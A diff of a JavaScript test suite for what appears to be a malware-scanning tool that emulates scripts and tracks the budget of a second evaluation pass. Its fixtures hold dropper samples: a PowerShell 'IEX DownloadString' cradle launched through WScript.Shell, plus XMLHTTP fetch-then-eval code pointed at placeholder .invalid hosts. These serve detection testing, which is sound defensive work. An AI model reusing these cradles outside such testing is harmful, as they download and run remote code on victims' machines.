@@ -21,13 +21,23 @@ const facts = require('../helpers/load-bundle.js');
 const plain = (v) => JSON.parse(JSON.stringify(v));
 // (`opts.model`: false, the first evaluation alone; 'only', the host
 // model's alone; else both, as every caller runs them: JsEval.run.)
+// (`opts.budget`: the file's. `opts.allowance`: what the file's second
+// evaluations have, in place of the default (ScriptEval `startModel`);
+// a budget given its time has the allowance given the same, so the
+// clock decides neither. `opts.quarter`: as the finder runs a script on
+// a quarter of the file's budget.)
 function run(src, opts) {
   const b = SE.makeBudget(opts && opts.budget);
-  const o = { self: opts && opts.self ? new TextEncoder().encode(src) : null, page: !!(opts && opts.page) };
+  if (opts && opts.allowance) b.model = Object.assign({}, opts.allowance);
+  else if (opts && opts.budget && opts.budget.ms) b.model = { steps: 5000000, ms: opts.budget.ms };
+  const o = { self: opts && opts.self ? new TextEncoder().encode(src) : null, page: !!(opts && opts.page), quarter: !!(opts && opts.quarter) };
   if (opts && 'model' in opts) o.model = opts.model;
   const r = plain(L.JsEval.run([src], b, null, o)[0]);
   return { r, b, said: plain(SE.statements(r).map(s => s.text)) };
 }
+// What a run left of the file's budget, the clock apart: every field an
+// evaluation after it reads.
+const left = (b) => ({ steps: b.steps, maxSteps: b.maxSteps, mem: b.mem, churned: b.churned, spent: b.spent, kind: b.kind, nextCheck: b.nextCheck, rewrite: b.rewrite ? b.rewrite.steps : null });
 // The layers the host model's own evaluation runs: what the model
 // itself knows of a value. (The run's layers are the first evaluation's,
 // then those only the model found.)
@@ -947,8 +957,8 @@ test('memory: what the files hold is charged to the budget, kept up to a cap, an
   const big = "var c = '0123456789abcdef'; while (c.length < 65536) c += c;\n";
   const src = big + "var f = new ActiveXObject('Scripting.FileSystemObject'); for (var i = 0; i < 200; i++) { var t = f.CreateTextFile('C:\\\\t\\\\f' + i + '.txt', true); t.Write(c); t.Close(); }";
   const { r, b } = run(src);
-  // (What the model's evaluation held at its end; given back after it,
-  // the budget holds what the first evaluation left.)
+  // (What the model's evaluation held at its end, on its own budget:
+  // the file's holds what the first evaluation left.)
   assert.ok(r.model.mem >= 4 * 1024 * 1024, String(r.model.mem));
   assert.ok(b.mem < r.model.mem, String(b.mem));
   assert.ok(r.worldMore.fileText > 0, JSON.stringify(r.worldMore));
@@ -1262,8 +1272,11 @@ test('two evaluations: each shape has its layer and its finding without the mode
   // one run and not the other.)
   const LONG = { ms: 60000 };
   for (const [name, src] of HOST_SHAPES.concat(LOSS_SHAPES)) {
-    const first = run(src, { model: false, budget: LONG });
-    const off = first.r, on = run(src, { budget: LONG }).r;
+    const first = run(src, { model: false, budget: LONG }), both = run(src, { budget: LONG });
+    const off = first.r, on = both.r;
+    // (And the file's budget after both evaluations is what the first
+    // alone leaves.)
+    assert.deepEqual(left(both.b), left(first.b), name);
     assert.deepEqual(Object.keys(off).sort(), ['computedKeys', 'counts', 'layers', 'resolved', 'stopped', 'text'], name);
     assert.ok(off.layers.some(l => l.code === MARK), name);
     assert.equal(on.text, off.text, name);
@@ -1284,7 +1297,7 @@ test('two evaluations: each shape has its layer and its finding without the mode
   }
 });
 
-test('two evaluations: the second runs on what the first left of the budget, gives its memory back, and says when it did not run or ended early', () => {
+test('two evaluations: the second runs on an allowance of its own, leaves the file\'s budget as the first left it, and says when it did not run or ended early', () => {
   const src = HOST2 + 'var p = fso.BuildPath("C:\\\\t", "a.txt"); WScript.Echo(p);\n' + XHR + 'eval(x.responseText);';
   const LONG = { ms: 60000 };
   const off = run(src, { model: false, budget: LONG }), on = run(src, { budget: LONG });
@@ -1296,15 +1309,22 @@ test('two evaluations: the second runs on what the first left of the budget, giv
   assert.deepEqual(off.said, []);
   assert.equal(on.r.model.ran, true);
   assert.equal(on.r.model.stopped, null);
-  assert.ok(on.b.steps > off.b.steps, on.b.steps + ' ' + off.b.steps);
-  assert.equal(on.b.mem, off.b.mem);
+  // Nothing the second spent is the file's: its steps, its memory, a
+  // stop, the rewrite's allowance. What it spent is off its allowance.
+  assert.deepEqual(left(on.b), left(off.b));
+  assert.ok(on.b.model.steps < 5000000 && on.b.model.steps > 0, String(on.b.model.steps));
+  assert.equal(off.b.model.steps, 5000000);
+  // (The file's deadline moved by the time it took, and by no more.)
+  assert.ok(on.b.away >= 0 && on.b.away < 60000, String(on.b.away));
+  assert.ok(Math.abs(on.b.model.ms - (60000 - on.b.away)) < 0.001);
   // Nothing of the host model met: the second does not run, and spends
   // nothing.
   const quiet = 'var a = "ht" + "tp://marker.example.invalid/"; document.title = a; var e = eval("1 + 1");';
   const q = run(quiet, { budget: LONG }), q0 = run(quiet, { model: false, budget: LONG });
   assert.equal(q.r.model.skipped, true);
   assert.equal(q.r.model.ran, false);
-  assert.equal(q.b.steps, q0.b.steps);
+  assert.deepEqual(left(q.b), left(q0.b));
+  assert.equal(q.b.model.steps, 5000000);
   assert.deepEqual(q.r.layers, q0.r.layers);
   // `eval` read as a value is the second's to run: it runs, and adds the
   // layer after the first's.
@@ -1314,24 +1334,55 @@ test('two evaluations: the second runs on what the first left of the budget, giv
     assert.deepEqual(v0.r.layers, [], t);
     assert.deepEqual(v.r.layers.map(l => l.code), ['var u = 1;'], t);
     assert.equal(v.r.text, v0.r.text, t);
+    // (A layer only the second found is written back on what the second
+    // left of its own budget: the file's rewrite allowance is the
+    // first's.)
+    assert.deepEqual(left(v.b), left(v0.b), t);
   }
   // A page's `onload` handler is the model's too.
   assert.equal(run('function go() { var a = 1; } window.onload = go;', { page: true }).r.model.ran, true);
   assert.equal(run('function go() { var a = 1; } window.onload = go;').r.model.skipped, true);
-  // A few steps left after the first: the second ends early and says so;
-  // the first's result stands.
-  const tight = run(src, { budget: { maxSteps: off.b.steps + 5, ms: 60000 } });
+  // A few steps of the allowance left: the second ends early and says
+  // so; the first's result stands, and so does the file's budget.
+  const tight = run(src, { budget: LONG, allowance: { steps: 60, ms: 60000 } });
   assert.equal(tight.r.stopped, null);
   assert.equal(tight.r.text, off.r.text);
   assert.deepEqual(tight.r.layers, off.r.layers);
-  assert.match(String(tight.r.model.stopped), /step budget/);
+  assert.match(String(tight.r.model.stopped), /step budget of 60 spent/);
   assert.deepEqual(tight.said, []);
-  // The first spends the budget: the second does not run, and says so.
+  assert.deepEqual(left(tight.b), left(off.b));
+  // A script run on a quarter of the file's budget: a quarter of what
+  // the allowance has left.
+  assert.match(String(run(src, { budget: LONG, allowance: { steps: 240, ms: 60000 }, quarter: true }).r.model.stopped), /step budget of 60 spent/);
+  // The first spends the file's budget: the second still runs, on its
+  // own, and the file's budget stays spent as the first left it.
   const long = HOST2 + 'var q = 0; for (var i = 0; i < 2000; i++) q += i;\n' + XHR + 'eval(x.responseText);';
-  const none = run(long, { budget: { maxSteps: Math.floor(run(long, { model: false, budget: LONG }).b.steps / 2), ms: 60000 } });
-  assert.match(String(none.r.stopped), /step budget/);
+  const half = { maxSteps: Math.floor(run(long, { model: false, budget: LONG }).b.steps / 2), ms: 60000 };
+  const spent = run(long, { budget: half }), spent0 = run(long, { model: false, budget: half });
+  assert.match(String(spent.r.stopped), /step budget/);
+  assert.equal(spent.r.model.ran, true);
+  assert.equal(spent.r.model.stopped, null);
+  assert.equal(spent.said.length, 1);
+  assert.equal(spent.b.kind, 'steps');
+  assert.deepEqual(left(spent.b), left(spent0.b));
+  // The allowance is spent: the second does not run, and says so.
+  const none = run(src, { budget: LONG, allowance: { steps: 0, ms: 60000 } });
+  assert.equal(none.r.stopped, null);
   assert.equal(none.r.model.ran, false);
-  assert.match(none.r.model.stopped, /^not run: step budget/);
+  assert.match(none.r.model.stopped, /^not run: the allowance of the file's second evaluations is spent/);
+  assert.deepEqual(left(none.b), left(off.b));
+  assert.equal(run(src, { budget: LONG, allowance: { steps: 5000000, ms: 0 } }).r.model.ran, false);
+  // The memory the second may hold is what the file's cap has left: the
+  // two never hold more than the cap together.
+  const big = 'var sh = new ActiveXObject("WScript.Shell"); var s = "0123456789abcdef"; while (s.length < 524288) s += s; var a = []; for (var i = 0; i < 8; i++) a.push(s + i);\n' + XHR + 'eval(x.responseText);';
+  const m0 = run(big, { model: false, budget: LONG });
+  assert.ok(m0.b.mem > 4 * 1048576, String(m0.b.mem));
+  const fits = run(big, { budget: LONG }), over = run(big, { budget: { ms: 60000, maxMem: Math.floor(m0.b.mem * 1.5) } });
+  assert.equal(fits.r.model.stopped, null);
+  assert.equal(over.r.stopped, null);
+  assert.match(String(over.r.model.stopped), /memory budget/);
+  assert.deepEqual(left(over.b), left(m0.b));
+  assert.equal(over.b.spent, null);
   // Said in the report's Evaluation facts, with nothing else to list,
   // for a script with a dropper's shapes; a plain library is quiet.
   const d = new L.EncodedContentDetector();
@@ -1345,20 +1396,140 @@ test('two evaluations: the second runs on what the first left of the budget, giv
   const RF = facts.loadModules(['src/constants.js', 'src/report-facts.js'], { expose: ['ReportFacts'] }).ReportFacts;
   const b0 = plain(d._scriptEvalBehaviour(Object.assign({ lang: 'js' }, none.r), Object.assign([], { left: 0 })));
   const g = Object.fromEntries(plain(RF.collect({ scriptBehaviour: [b0] }, {}).groups).map(x => [x.key, x]));
-  assert.ok(g['script.evaluation'].pairs.some(([k, v]) => k === 'Stopped' && /^not run: step budget/.test(v)), JSON.stringify(g['script.evaluation']));
+  assert.ok(g['script.evaluation'].pairs.some(([k, v]) => k === 'Stopped' && /^not run: the allowance/.test(v)), JSON.stringify(g['script.evaluation']));
   // And noted on the file, as a stop is, when the first evaluation went
   // to its end and the script has a dropper's shapes.
-  const b1 = SE.makeBudget();
-  L.JsEval.run([src], b1, [L.JsEval.parseProgram(src, b1)], { model: false });
-  let noted = null;
-  for (const k of [5, 50, 200]) {
-    const d2 = new L.EncodedContentDetector();
-    d2._ownScriptEvalBudget = SE.makeBudget({ maxSteps: b1.steps + k, ms: 60000 });
-    const c = d2._findJScriptObfuscationCandidates(src, { formatTag: 'js' });
-    // (The candidate is kept for what its Evaluation facts say.)
-    if (c.length && c[0].stopped === null && c[0].model && c[0].model.stopped) { noted = plain(d2._ownScriptEvalBudget.notes || []); break; }
+  const d2 = new L.EncodedContentDetector();
+  d2._ownScriptEvalBudget = SE.makeBudget({ ms: 60000 });
+  d2._ownScriptEvalBudget.model = { steps: 60, ms: 60000 };
+  const c = d2._findJScriptObfuscationCandidates(src, { formatTag: 'js' });
+  // (The candidate is kept for what its Evaluation facts say.)
+  assert.ok(c.length && c[0].stopped === null && c[0].model && c[0].model.stopped, JSON.stringify(c.map(x => x.model)));
+  const noted = plain(d2._ownScriptEvalBudget.notes || []);
+  assert.ok(noted.some(n => /did not follow all this script does/.test(n.what) && /step budget/.test(n.why)), JSON.stringify(noted));
+});
+
+// A script that ends by starting PowerShell with a command line it
+// built. Its second evaluation spends the whole allowance (callbacks
+// asked what they give, each to the end of its steps): the cmd.exe and
+// PowerShell evaluators that read the command line after it run on the
+// file's budget as the first evaluation left it.
+const LAUNCH = 'var c = "power" + "shell -nop -c \\"IEX ((New-Object Net.WebClient).DownloadString(\'http://pay\'+\'load.example.invalid/x\'))\\"";\nsh.Run(c);';
+const SPENDS = 'var sh = new ActiveXObject("WScript.Shell");\n' + XHR + 'var t = x.responseText;\nfor (var i = 0; i < 400; i++) t.split("").map(function (c) { var k = 0; while (k < 100000) k++; return c.charCodeAt(0); });\n';
+// A scan with the second evaluation as it is, or without it (`model:
+// false` handed to every run): the findings by name and severity, the
+// addresses, and what is left of the file's budget after all of it.
+async function scanAs(src, model, tag) {
+  const d = new L.EncodedContentDetector();
+  const real = L.JsEval.run;
+  const models = [];
+  L.JsEval.run = (s, b, p, o) => { const r = real(s, b, p, model ? o : Object.assign({}, o, { model: false })); models.push(r[0].model || null); return r; };
+  let list;
+  try { list = await d.scan(src, new TextEncoder().encode(src), { fileType: tag || 'js', formatTag: tag || 'js' }); } finally { L.JsEval.run = real; }
+  const encs = [], urls = [], rows = [];
+  const walk = (fs) => { for (const f of fs || []) { if (!f) continue; encs.push(f.encoding + ':' + f.severity); for (const i of f.iocs || []) { if (i.type === PATTERN) rows.push(i.url); else urls.push(i.url); } walk(f.innerFindings); } };
+  walk(list);
+  const b = d._finderBudget.scriptEval;
+  return { encs, urls, rows, models: plain(models), b, left: left(b), notes: plain(b.notes || []) };
+}
+
+test('two evaluations: a command line the script starts is read as without the second, which spent its allowance', async () => {
+  const off = await scanAs(SPENDS + LAUNCH, false), on = await scanAs(SPENDS + LAUNCH, true);
+  for (const v of [off, on]) {
+    assert.ok(v.encs.includes('JScript deobfuscation:critical'), v.encs.join(','));
+    assert.ok(v.encs.includes('cmd.exe deobfuscation:critical'), v.encs.join(','));
+    assert.ok(v.encs.includes('cmd.exe powershell -Command:critical'), v.encs.join(','));
+    assert.equal(v.urls.filter(u => u === 'http://payload.example.invalid/x').length, 3, v.urls.join(' '));
   }
-  assert.ok(noted && noted.some(n => /did not follow all this script does/.test(n.what) && /step budget/.test(n.why)), JSON.stringify(noted));
+  // The second ran, spent its allowance, and says so.
+  assert.equal(on.models[0].ran, true);
+  assert.match(String(on.models[0].stopped), /(?:step|time) budget/);
+  assert.ok(on.notes.some(n => /did not follow all this script does/.test(n.what)), JSON.stringify(on.notes));
+  // (A loop cut short ends the evaluation with its reserve of steps
+  // unspent.)
+  assert.ok(on.b.model.steps <= 500000 || on.b.model.ms < 1, JSON.stringify(on.b.model));
+  // After the whole scan (the JScript, then the command line read by the
+  // cmd.exe and PowerShell evaluators) the file's budget is the same.
+  assert.deepEqual(on.left, off.left);
+  // Every finding and address without the second is there with it.
+  for (const e of off.encs) assert.ok(on.encs.includes(e), e);
+  assert.deepEqual(on.urls, off.urls);
+});
+
+test('two evaluations: the allowance is one for all the scripts of a file', async () => {
+  const src = HOST2 + XHR + 'eval(x.responseText);';
+  const A = 'the answer to GET http://dl.example.invalid/next is run as code (eval)';
+  const LONG = { ms: 60000 };
+  const cost = 5000000 - run(src, { budget: LONG }).b.model.steps;
+  assert.ok(cost > 20, String(cost));
+  // Three runs on one budget, with the allowance of one and a half: the
+  // first has what it needs, the second what is left, the third nothing.
+  const b = SE.makeBudget(LONG), b0 = SE.makeBudget(LONG);
+  b.model = { steps: Math.floor(cost * 1.5), ms: 60000 };
+  const three = [0, 1, 2].map(() => plain(L.JsEval.run([src], b, null, {})[0]));
+  for (let i = 0; i < 3; i++) L.JsEval.run([src], b0, null, { model: false });
+  assert.equal(three[0].model.stopped, null);
+  assert.deepEqual(plain(SE.statements(three[0]).map(s => s.text)), [A]);
+  assert.match(String(three[1].model.stopped), /step budget/);
+  assert.equal(three[2].model.ran, false);
+  assert.match(three[2].model.stopped, /^not run: the allowance/);
+  assert.ok(b.model.steps < 1, String(b.model.steps));
+  // And the file's budget is what three first evaluations leave.
+  assert.deepEqual(left(b), left(b0));
+  // Through the finder: a script, and a second one the file holds as
+  // Base64, decoded and evaluated after it. The first's second
+  // evaluation spends the allowance; the other's does not run, and its
+  // command line is still read.
+  const inner = SPENDS.replace(/dl\.example/, 'two.example') + LAUNCH.replace('load.example', 'load2.example');
+  const file = SPENDS + LAUNCH + '\nvar next = "' + Buffer.from(inner).toString('base64') + '";\n';
+  const off = await scanAs(file, false), on = await scanAs(file, true);
+  assert.ok(off.models.length >= 2, String(off.models.length));
+  assert.equal(on.models.length, off.models.length);
+  assert.equal(on.models[0].ran, true);
+  assert.match(String(on.models[0].stopped), /(?:step|time) budget/);
+  // (What a loop cut short left of the allowance is the next one's, and
+  // goes the same way.)
+  for (const m of on.models.slice(1)) assert.match(String(m.stopped), /(?:step|time) budget|^not run: the allowance/);
+  assert.ok(on.b.model.steps <= 500000 || on.b.model.ms < 1, JSON.stringify(on.b.model));
+  for (const v of [off, on]) for (const u of ['http://payload.example.invalid/x', 'http://payload2.example.invalid/x']) assert.ok(v.urls.includes(u), u + ' ' + v.urls.join(' '));
+  assert.deepEqual(on.left, off.left);
+  for (const e of off.encs) assert.ok(on.encs.includes(e), e);
+  assert.deepEqual(on.urls, off.urls);
+});
+
+test('two evaluations: any member of WScript, in any case and through an alias, is something of a host: the second runs', async () => {
+  const REST = 'x.open("GET", "http://dl.example.invalid/a.txt", false); x.send(); eval(x.responseText);';
+  const A = 'the answer to GET http://dl.example.invalid/a.txt is run as code (eval)';
+  for (const t of [
+    'var x = WScript.createobject("MSXML2.XMLHTTP"); ' + REST,
+    'var x = WScript.CREATEOBJECT("MSXML2.XMLHTTP"); ' + REST,
+    'var w = this.WScript; var x = w.createObject("MSXML2.XMLHTTP"); ' + REST,
+    'var w = WScript, co = "create" + "object"; var x = w[co]("MSXML2.XMLHTTP"); ' + REST,
+    'var o = { h: WScript }; var x = o.h["createOBJECT"]("MSXML2.XMLHTTP"); ' + REST,
+  ]) {
+    const v = run(t);
+    assert.equal(v.r.model.skipped, false, t);
+    assert.equal(v.r.model.ran, true, t);
+    assert.deepEqual(v.said, [A], t);
+    // (And the finding has the row.)
+    const f = evalFinding(await scan(t));
+    assert.ok(f && f.iocs.some(i => i.type === PATTERN && /^Download and run: /.test(i.url)), t);
+  }
+  // Any member read or called, whatever the model makes of it.
+  for (const t of ['WScript.Echo("a");', 'var n = WScript.Name;', 'var v = WScript.version;', 'WScript.Quit(0);', 'var f = WScript.nosuchmember;', 'WScript["sl" + "eep"](10);']) assert.equal(run(t).r.model.ran, true, t);
+  // A script that names it and reads nothing of it, or meets no host at
+  // all, has no second evaluation.
+  for (const t of ['var w = WScript; var a = "x" + "y";', 'var s = "WScript.Echo"; var a = s.length;', 'var a = "ht" + "tp://marker.example.invalid/"; document.title = a;']) assert.equal(run(t).r.model.skipped, true, t);
+});
+
+test('hostile: a callback run to see what it gives, stopped at the end of its steps, holds nothing after', () => {
+  const T = 'var t = x.responseText;\n';
+  // Each time it is asked, the callback fills an array and then never
+  // ends: what it held when it was stopped is given back.
+  const loop = (n) => XHR + T + 'for (var i = 0; i < ' + n + '; i++) t.split(",").map(function (c) { var a = []; for (var k = 0; k < 2000; k++) a.push("' + 'v'.repeat(64) + '" + k); for (;;) k++; });';
+  const one = run(loop(1), { model: 'only', budget: { ms: 60000 } }), many = run(loop(100), { model: 'only', budget: { ms: 60000 } });
+  assert.equal(many.r.stopped, null);
+  assert.ok(many.b.mem <= one.b.mem + 4096, many.b.mem + ' ' + one.b.mem);
 });
 
 test('two evaluations: the second reads the programs again; what it notes on them, the functions it calls and the handlers it runs reach nothing of the first', () => {
